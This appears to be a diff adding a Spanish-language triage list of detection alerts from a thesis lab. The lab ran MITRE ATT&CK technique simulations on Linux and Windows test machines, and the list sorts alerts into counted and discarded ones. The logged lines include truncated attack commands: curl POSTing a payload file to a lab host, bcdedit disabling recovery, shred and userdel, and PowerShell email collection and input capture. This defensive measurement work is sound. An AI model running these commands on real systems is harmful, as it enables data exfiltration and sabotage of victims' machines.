@@ -1,0 +1,168 @@
+
+######## linux CONTADAS
+ATA024_iter1  80790  juicio:SI/SI                                 origen=ARBOL
+               pid 3404<-3403 /usr/sbin/userdel | /home/angel/lab-attack/ATA024
+ATA029_rev2   80792  programa:head                                origen=ARBOL
+               pid 3694<-3693 head -c 15 ./gta.db | /home/angel/lab-attack/ATA029
+ATA038_iter1  80791  juicio:SI/SI                                 origen=SISTEMA
+               pid 3480<-3443 /usr/bin/rm | /
+ATA038_iter2  80791  juicio:SI/SI                                 origen=SISTEMA
+               pid 1487<-824 /usr/bin/mv | /
+ATA047_iter1  80792  programa:curl                                origen=ARBOL
+               pid 3493<-3473 curl --silent --output /dev/null --max-time 15 http://127.0.0.1:9094/ping | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:xargs                               origen=ARBOL
+               pid 3497<-3473 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:xargs                               origen=ARBOL
+               pid 3526<-3473 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:curl                                origen=ARBOL
+               pid 3589<-3473 curl --silent --output /dev/null --max-time 15 http://127.0.0.1:9094/ping | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:xargs                               origen=ARBOL
+               pid 3592<-3473 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:curl                                origen=ARBOL
+               pid 3631<-3473 curl --silent --output /dev/null --max-time 15 http://127.0.0.1:9094/ping | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:xargs                               origen=ARBOL
+               pid 3710<-3473 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:xargs                               origen=ARBOL
+               pid 3858<-3473 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:xargs                               origen=ARBOL
+               pid 3874<-3473 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:xargs                               origen=ARBOL
+               pid 3936<-3473 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:xargs                               origen=ARBOL
+               pid 3949<-3473 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:xargs                               origen=ARBOL
+               pid 4168<-3473 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA047_iter1  80792  programa:xargs                               origen=ARBOL
+               pid 4236<-3473 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA047_iter2  80792  programa:timeout                             origen=ARBOL
+               pid 3486<-3476 timeout --signal=TERM 15s xargs -P 20 -I{} curl --silent --output /dev/null --max-time 15  | /home/angel/lab-attack/ATA047
+ATA047_iter2  80792  programa:xargs                               origen=ARBOL
+               pid 3991<-3487 /usr/bin/xargs | /home/angel/lab-attack/ATA047
+ATA055_iter1  80792  programa:busybox                             origen=ARBOL
+               pid 3427<-3423 busybox --list | /home/angel/lab-attack/ATA055
+
+######## linux DESCARTADAS
+ATA005_iter2  80792  R1:preparacion_lanzador_o_arranque           origen=SSH
+               pid 3134<-3133 /usr/bin/env -i PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin run-part | /
+ATA005_iter2  80791  R4:fichero_del_laboratorio                   origen=ARBOL
+               pid 3301<-3289 /usr/bin/shred | /home/angel/lab-attack/ATA005
+ATA021_iter1  80792  R3:programa_no_es_de_la_tecnica              origen=ARBOL
+               pid 3356<-3352 rm -f /home/angel/lab-attack/ATA021/fired.ok | /home/angel/lab-attack/ATA021
+ATA022_iter1  80792  R3:programa_no_lanzado_por_el_guion          origen=SISTEMA
+               pid 3592<-1332 sh -c -- /bin/ps -p 191 > /dev/null 2>&1 | /var/ossec
+ATA022_iter2  80791  R5:fondo                                     origen=SISTEMA
+               pid 3613<-1 /usr/lib/systemd/systemd-user-runtime-dir | /
+ATA029_iter1  80792  R3:programa_no_es_de_la_tecnica              origen=ARBOL
+               pid 3383<-3380 cat | /home/angel/lab-attack/ATA029
+ATA032_iter1  80792  R3:programa_no_es_de_la_tecnica              origen=ARBOL
+               pid 3325<-3309 date -u +%Y-%m-%dT%H:%M:%SZ | /home/angel/lab-attack/ATA032
+ATA035_iter1  80792  R3:programa_no_lanzado_por_el_guion          origen=SISTEMA
+               pid 3747<-1338 sh -c -- /bin/ps -p 84 > /dev/null 2>&1 | /var/ossec
+ATA037_iter1  80792  R3:programa_no_es_de_la_tecnica              origen=ARBOL
+               pid 3386<-3384 awk {print $1} | /home/angel/lab-attack/ATA037
+ATA037_iter2  80792  R1:preparacion_lanzador_o_arranque           origen=SSH
+               pid 3170<-3167 date -d now - 125.34 seconds +%s | /
+ATA037_rev1   80791  juicio:NO/NO                                 origen=SISTEMA
+               pid 3393<-519 /usr/bin/udevadm | /
+ATA038_rev1   80782  juicio:DUDA/SI                               origen=SISTEMA
+               pid 2771<-1 /usr/lib/systemd/systemd | /
+ATA040_iter1  80792  R3:programa_no_lanzado_por_el_guion          origen=SISTEMA
+               pid 3625<-3624 /bin/ps -p 233 | /var/ossec
+ATA042_iter1  80792  R3:programa_no_es_de_la_tecnica              origen=DELEGADO
+               pid 3300<-3299 sha256sum /home/angel/lab-attack/ATA042/extracto_clientes_2026.txt | /home/angel/lab-attack/ATA042
+ATA043_iter2  5715   R1:preparacion_lanzador_o_arranque           origen=SSH
+               Nov 20 07:34:12 victima-linux sshd[3052]: Accepted publickey for angel from 192.168.65.1 port 60493 ssh2: ED25519 SHA256:zXJ5XygPDQRSvB6zZ3O
+ATA047_iter1  80792  R3:programa_no_es_de_la_tecnica              origen=ARBOL
+               pid 3463<-3462 date -u +%Y-%m-%dT%H:%M:%SZ | /home/angel/lab-attack/ATA047
+ATA051_iter2  80792  R3:programa_no_lanzado_por_el_guion          origen=SISTEMA
+               pid 4491<-4490 /bin/ps -p 262 | /var/ossec
+ATA054_iter1  80792  R3:programa_no_es_de_la_tecnica              origen=ARBOL
+               pid 3511<-3470 /usr/bin/ip | /home/angel/lab-attack/ATA054
+ATA055_iter2  80792  R3:programa_no_es_de_la_tecnica              origen=ARBOL
+               pid 3399<-3398 date -u +%Y-%m-%dT%H:%M:%SZ | /home/angel/lab-attack/ATA055
+ATA055_iter2  80792  R3:programa_no_es_de_la_tecnica              origen=ARBOL
+               pid 3464<-3463 ip link show vdhcp0 | /home/angel/lab-attack/ATA055
+
+######## windows CONTADAS
+ATA063_iter2  67027  programa:bcdedit.exe                         origen=ARBOL
+               Security/4688 \"C:\\lab-attack\\ATA063\\bcdedit.exe\" /set {default} recoveryenabled no
+ATA063_iter2  67027  programa:reagentc.exe                        origen=ARBOL
+               Security/4688 \"C:\\lab-attack\\ATA063\\reagentc.exe\" /info
+ATA065_iter2  60160  juicio:SI/SI                                 origen=SIN_PROCESO
+               Security/4729 None
+ATA065_iter2  60111  juicio:SI/SI                                 origen=SIN_PROCESO
+               Security/4726 tfg_toy_1531
+ATA067_iter1  60775  juicio:SI/SI                                 origen=SIN_PROCESO
+               Application/6000 
+ATA067_iter1  60805  juicio:SI/SI                                 origen=SIN_PROCESO
+               Application/102 
+ATA067_iter2  60775  juicio:SI/SI                                 origen=SIN_PROCESO
+               Application/6000 
+ATA068_iter2  91820  juicio:SI/SI                                 origen=GUION
+               PowerShell/Operational/4104 $ErrorActionPreference = 'Continue' $ProgressPreference = 'SilentlyContinue' $dir = Split-Path -Parent $MyInvocation.MyC
+ATA073_iter1  92213  juicio:SI/SI                                 origen=GUION
+               Sysmon/Operational/11 C:\\Users\\angel\\AppData\\Local\\Temp\\25uqwm0l\\25uqwm0l.dll
+ATA073_iter2  92213  juicio:SI/SI                                 origen=GUION
+               Sysmon/Operational/11 C:\\Users\\angel\\AppData\\Local\\Temp\\qbrr0l1j\\qbrr0l1j.dll
+ATA073_iter2  92213  juicio:SI/SI                                 origen=ARBOL
+               Sysmon/Operational/11 C:\\Users\\angel\\AppData\\Local\\Temp\\qbrr0l1j\\qbrr0l1j.dll
+ATA074_iter1  67027  programa:curl.exe                            origen=ARBOL
+               Security/4688 \"C:\\Windows\\System32\\curl.exe\" -s -S -X POST --data-binary @C:\\lab-attack\\ATA074\\payload.txt http://192.168.65.1
+ATA079_iter2  67027  programa:schtasks.exe                        origen=ARBOL
+               Security/4688 \"C:\\Windows\\system32\\schtasks.exe\" /query /tn TFG-ATA079 /fo LIST /v
+ATA079_iter2  67027  programa:schtasks.exe                        origen=ARBOL
+               Security/4688 \"C:\\Windows\\system32\\schtasks.exe\" /query /tn TFG-ATA079 /fo LIST /v
+ATA079_iter2  67027  programa:curl.exe                            origen=DELEGADO
+               Security/4688 \"C:\\Windows\\System32\\curl.exe\" -s -S -X POST --data-binary \"@C:\\lab-attack\\ATA079\\payload.txt\" http://192.168.
+ATA081_iter2  91819  juicio:SI/SI                                 origen=GUION
+               PowerShell/Operational/4104 # ATA081 - T1114.001 Local Email Collection (Windows) # Fuente ART: T1114.001 \"Email Collection with PowerShell Get-Inb
+ATA097_iter1  92213  juicio:SI/SI                                 origen=ARBOL
+               Sysmon/Operational/11 C:\\Users\\angel\\AppData\\Local\\Temp\\o4cmgqth\\o4cmgqth.dll
+ATA104_iter1  91803  juicio:SI/SI                                 origen=GUION
+               PowerShell/Operational/4104 # ATA104 - T1056.002 GUI Input Capture (Windows) # ART_adaptado: formulario GUI de juguete + SendKeys + captura PNG (S1,
+ATA104_iter2  91803  juicio:SI/SI                                 origen=GUION
+               PowerShell/Operational/4104 # ATA104 - T1056.002 GUI Input Capture (Windows) # ART_adaptado: formulario GUI de juguete + SendKeys + captura PNG (S1,
+ATA107_iter2  91819  juicio:SI/SI                                 origen=GUION
+               PowerShell/Operational/4104 # ATA107 - T1074.002 Remote Data Staging (Windows) # manual: subir 20 ficheros al WebDAV del host 192.168.65.1:9092 (sta
+
+######## windows DESCARTADAS
+ATA063_iter1  554    R4:fichero_del_laboratorio                   origen=SIN_PROCESO
+               FIM added c:\lab-attack\ata063\evidencias\bcdedit_bootstatuspolicy.out mtime=2026-11-20T17:37:58
+ATA064_iter2  594    juicio:NO/NO                                 origen=SIN_PROCESO
+               FIM modified HKEY_LOCAL_MACHINE\System\CurrentControlSet\Services mtime=2026-11-20T17:52:32
+ATA067_iter1  91816  juicio:NO/NO                                 origen=SISTEMA
+               PowerShell/Operational/4104 secedit /export /cfg $env:TEMP\\secpol.cfg; Get-Content $env:TEMP\\secpol.cfg | Select-String LockoutDuration; Remove-It
+ATA067_iter2  92307  juicio:NO/SI                                 origen=SISTEMA
+               Sysmon/Operational/13 HKLM\\System\\CurrentControlSet\\Services\\ConsentUxUserSvc_69317\\ImagePath
+ATA070_iter2  554    R4:fichero_del_laboratorio                   origen=SIN_PROCESO
+               FIM added c:\lab-attack\ata070\datos\item_16.txt mtime=2026-11-20T18:41:34
+ATA074_iter2  554    R4:fichero_del_laboratorio                   origen=SIN_PROCESO
+               FIM added c:\lab-attack\ata074\datos\exfil_13.txt mtime=2026-11-20T19:20:41
+ATA075_iter2  554    R4:fichero_del_laboratorio                   origen=SIN_PROCESO
+               FIM added c:\lab-attack\ata075\datos\doc_17.txt mtime=2026-11-20T19:30:43
+ATA089_iter1  752    R5:fondo                                     origen=SIN_PROCESO
+               FIM added em\CurrentControlSet\Services\BluetoothUserService_79a1e\TriggerInfo\0 mtime=None
+ATA089_iter2  67027  R3:programa_no_es_de_la_tecnica              origen=ARBOL
+               Security/4688 \\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1
+ATA093_iter2  554    R4:fichero_del_laboratorio                   origen=SIN_PROCESO
+               FIM added c:\lab-attack\ata093\datos\doc_12.txt mtime=2026-11-20T22:37:57
+ATA093_iter2  554    R4:fichero_del_laboratorio                   origen=SIN_PROCESO
+               FIM added c:\lab-attack\ata093\extraido\doc_13.txt mtime=2026-11-20T22:37:56
+ATA095_iter1  92052  R1:preparacion_lanzador_o_arranque           origen=SSH
+               Sysmon/Operational/1 \"c:\\windows\\system32\\cmd.exe\" /c \"\"C:\\Windows\\System32\\OpenSSH\\sftp-server.exe\"\"
+ATA096_iter1  752    R5:fondo                                     origen=SIN_PROCESO
+               FIM added CAL_MACHINE\System\CurrentControlSet\Services\WSearchIdxPi\Performance mtime=None
+ATA098_iter2  750    R5:fondo                                     origen=SIN_PROCESO
+               FIM modified Y_LOCAL_MACHINE\System\CurrentControlSet\Services\rdyboost\Diagnostics mtime=None
+ATA098_iter2  752    R5:fondo                                     origen=SIN_PROCESO
+               FIM added HKEY_LOCAL_MACHINE\System\CurrentControlSet\Services\WSearch mtime=None
+ATA099_iter1  550    R4:fichero_del_laboratorio                   origen=SIN_PROCESO
+               FIM modified c:\lab-attack\ata099\evidencias\ejecucion.out mtime=2026-11-20T23:34:35
+ATA103_iter1  752    R5:fondo                                     origen=SIN_PROCESO
+               FIM added AL_MACHINE\System\CurrentControlSet\Services\BcastDVRUserService_7e1be mtime=None
+ATA107_iter1  750    R5:fondo                                     origen=SIN_PROCESO
+               FIM modified es\bam\State\UserSettings\S-1-5-21-1482043165-117683334-829309250-1001 mtime=None
+ATA107_iter2  554    R4:fichero_del_laboratorio                   origen=SIN_PROCESO
+               FIM added c:\lab-attack\ata107\staging_local\stage_16.txt mtime=2026-11-21T01:09:36
+ATA109_iter1  67028  R5:fondo                                     origen=SIN_PROCESO
+               Security/4672 
